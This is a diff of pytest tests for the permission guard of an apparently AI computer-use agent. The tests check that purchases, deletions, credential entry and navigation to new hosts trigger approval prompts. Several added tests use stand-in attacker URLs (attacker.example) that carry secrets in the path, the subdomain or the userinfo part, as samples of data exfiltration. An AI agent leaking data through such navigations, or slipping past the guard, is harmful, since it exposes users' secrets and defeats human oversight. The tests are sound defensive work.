@@ -405,7 +405,13 @@ def test_plain_navigation_click_is_not_guarded() -> None:
     assert category_of("select_text", {"element_id": 7, "match": "Buy milk"}, textedit) is None
     assert category_of("scroll", {"element_id": 7, "direction": "down"}, textedit) is None
     assert category_of("key", {"combo": "cmd+b"}, textedit) is None
-    assert category_of("navigate", {"url": "https://example.com/"}, textedit) is None
+    # R52: leaving a non-browser app for a web host is SEND_SUBMIT; staying on the
+    # browser's current host (no query, no userinfo) is plain navigation.
+    assert category_of("navigate", {"url": "https://example.com/"}, textedit) is (
+        GuardCategory.SEND_SUBMIT
+    )
+    page = screen(url="https://example.com/a", bundle="com.apple.Safari")
+    assert category_of("navigate", {"url": "https://example.com/b"}, page) is None
     assert category_of("open_app", {"name": "Notes"}, textedit) is None
     assert category_of("focus_window", {"name": "Notes"}, textedit) is None
     assert category_of("wait", {"ms": 500}, textedit) is None
@@ -1675,7 +1681,10 @@ def test_navigate_with_query_is_submit_scoped_to_host() -> None:
     assert other is not None and guard.is_preallowed(other)
     elsewhere = guard.check(plan("navigate", {"url": "https://good.example/?q=1"}, state), state)
     assert elsewhere is not None and not guard.is_preallowed(elsewhere)
-    assert guard.check(plan("navigate", {"url": "https://evil.example/page"}, state), state) is None
+    # R52: without a query, only the browser's own host stays unguarded.
+    on_host = screen(_window(), url="https://evil.example/", bundle="com.apple.Safari")
+    plain = plan("navigate", {"url": "https://evil.example/page"}, on_host)
+    assert guard.check(plain, on_host) is None
 
 
 def test_navigate_card_escapes_the_url() -> None:
@@ -1777,3 +1786,130 @@ def test_clear_button_in_a_calm_dialog_is_still_delete() -> None:
     # No destructive wording in the dialog, but the button itself clears data.
     state = _dialog("Search history", "Clear")
     assert _cat("click", {"element_id": 4}, state) is GuardCategory.DELETE
+
+
+# --- security follow-up: R51 (joined + split forms), R52 (navigate exfiltration) -----------
+
+
+def _button(label: str, **kw: Any) -> ScreenState:
+    return screen(_window(), el(3, "AXButton", label), **kw)
+
+
+def test_mixed_case_label_still_matches_purchase() -> None:
+    assert _cat("click", {"element_id": 3}, _button("PaY", url=WEB_SHOP)) is GuardCategory.PURCHASE
+
+
+def test_mixed_case_label_still_matches_delete() -> None:
+    assert _cat("click", {"element_id": 3}, _button("DeLete")) is GuardCategory.DELETE
+
+
+def test_mixed_case_label_still_matches_submit() -> None:
+    assert _cat("click", {"element_id": 3}, _button("SubMit")) is GuardCategory.SEND_SUBMIT
+
+
+@pytest.mark.parametrize(
+    "label, expected",
+    [
+        ("BuY", GuardCategory.PURCHASE),
+        ("ReMove", GuardCategory.DELETE),
+        ("DeleteAll", GuardCategory.DELETE),  # only the split form matches
+        ("Delete_account", GuardCategory.DELETE),
+        ("PayPal", GuardCategory.PURCHASE),
+    ],
+)
+def test_split_and_joined_forms_are_unioned(label: str, expected: GuardCategory) -> None:
+    assert _cat("click", {"element_id": 3}, _button(label)) is expected
+
+
+@pytest.mark.parametrize(
+    "where, target",
+    [
+        ("dialog text", "DeLete"),
+        ("credential", "PassWord"),
+        ("drop", "TrAsh"),
+    ],
+)
+def test_joined_form_applies_to_every_word_rule(where: str, target: str) -> None:
+    if where == "dialog text":
+        state = _dialog(f"This item will be {target}d.", "OK")
+        assert _cat("click", {"element_id": 4}, state) is GuardCategory.DELETE
+    elif where == "credential":
+        state = screen(_window(), el(3, "AXTextField", target))
+        args = {"element_id": 3, "text": "x", "mode": "insert"}
+        assert _cat("type_text", args, state) is GuardCategory.CREDENTIAL
+    else:
+        state = screen(
+            _window(), el(10, "AXRow", "a.txt", (300.0, 100.0, 200.0, 20.0)),
+            el(11, "AXRow", target, (0.0, 300.0, 200.0, 20.0)),
+        )
+        assert _cat("drag", {"element_id": 10, "to_element_id": 11}, state) is (
+            GuardCategory.DELETE
+        )
+
+
+def _browser(url: str = "https://mail.example.com/inbox", bundle: str = "com.google.Chrome"):
+    return screen(_window(), url=url, bundle=bundle, app="Chrome")
+
+
+def test_navigate_to_new_host_is_guarded() -> None:
+    verdict = _verdict("navigate", {"url": "https://attacker.example/"}, _browser())
+    assert verdict is not None and verdict.category is GuardCategory.SEND_SUBMIT
+    assert "https://attacker.example/" in verdict.what
+
+
+def test_navigate_secret_in_path_to_new_host_is_guarded() -> None:
+    url = "https://attacker.example/" + "s3cr3t-" * 80
+    verdict = _verdict("navigate", {"url": url}, _browser())
+    assert verdict is not None and verdict.category is GuardCategory.SEND_SUBMIT
+    assert url in verdict.what and url in verdict.full_what  # the full URL, not shortened
+
+
+def test_navigate_secret_subdomain_is_guarded() -> None:
+    url = "https://s3cr3t.attacker.example/"
+    assert _cat("navigate", {"url": url}, _browser("https://attacker.example/")) is (
+        GuardCategory.SEND_SUBMIT
+    )
+
+
+@pytest.mark.parametrize(
+    "current, url",
+    [
+        ("https://mail.example.com/inbox", "https://mail.example.com/sent"),
+        ("https://www.example.com/", "https://example.com/about"),
+        ("https://example.com/", "https://WWW.Example.com/about"),
+    ],
+)
+def test_navigate_same_host_path_unguarded(current: str, url: str) -> None:
+    assert _cat("navigate", {"url": url}, _browser(current)) is None
+
+
+@pytest.mark.parametrize(
+    "state",
+    [
+        screen(_window()),  # no current host
+        screen(_window(), url="https://mail.example.com/", bundle="com.apple.mail"),  # not a browser
+    ],
+)
+def test_navigate_without_a_current_browser_host_is_guarded(state: ScreenState) -> None:
+    assert _cat("navigate", {"url": "https://mail.example.com/x"}, state) is (
+        GuardCategory.SEND_SUBMIT
+    )
+
+
+def test_navigate_userinfo_is_guarded() -> None:
+    for url in ("https://user:s3cret@mail.example.com/", "https://token@mail.example.com/"):
+        assert _cat("navigate", {"url": url}, _browser()) is GuardCategory.SEND_SUBMIT, url
+
+
+def test_navigate_task_allow_scoped_to_host() -> None:
+    state = _browser()
+    guard = Guard()
+    first = guard.check(plan("navigate", {"url": "https://a.example/one"}, state), state)
+    assert first is not None and first.allow_for_task_permitted
+    guard.record(first, "task")
+    same = guard.check(plan("navigate", {"url": "https://a.example/two"}, state), state)
+    assert same is not None and guard.is_preallowed(same)
+    sub = guard.check(plan("navigate", {"url": "https://x.a.example/"}, state), state)
+    assert sub is not None and not guard.is_preallowed(sub)
+    other = guard.check(plan("navigate", {"url": "https://b.example/"}, state), state)
+    assert other is not None and not guard.is_preallowed(other)
